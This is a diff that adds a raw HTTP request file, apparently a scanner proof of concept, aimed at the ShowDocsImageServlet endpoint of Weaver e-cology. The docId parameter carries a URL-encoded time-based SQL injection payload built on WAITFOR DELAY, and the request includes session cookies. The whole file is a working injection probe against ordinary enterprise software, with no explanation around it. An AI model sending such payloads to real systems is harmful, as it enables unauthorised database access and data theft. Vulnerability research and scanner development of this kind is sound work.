@@ -1,0 +1,6 @@
+GET /weaver/weaver.docs.docs.ShowDocsImageServlet?docId=1%20WAITFOR%20DELAY%20'0%3a0%3a0' HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Cookie: JSESSIONID=aaaXESw-8zhzlc-6bfm9y; ecology_JSessionid=aaaXESw-8zhzlc-6bfm9y
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
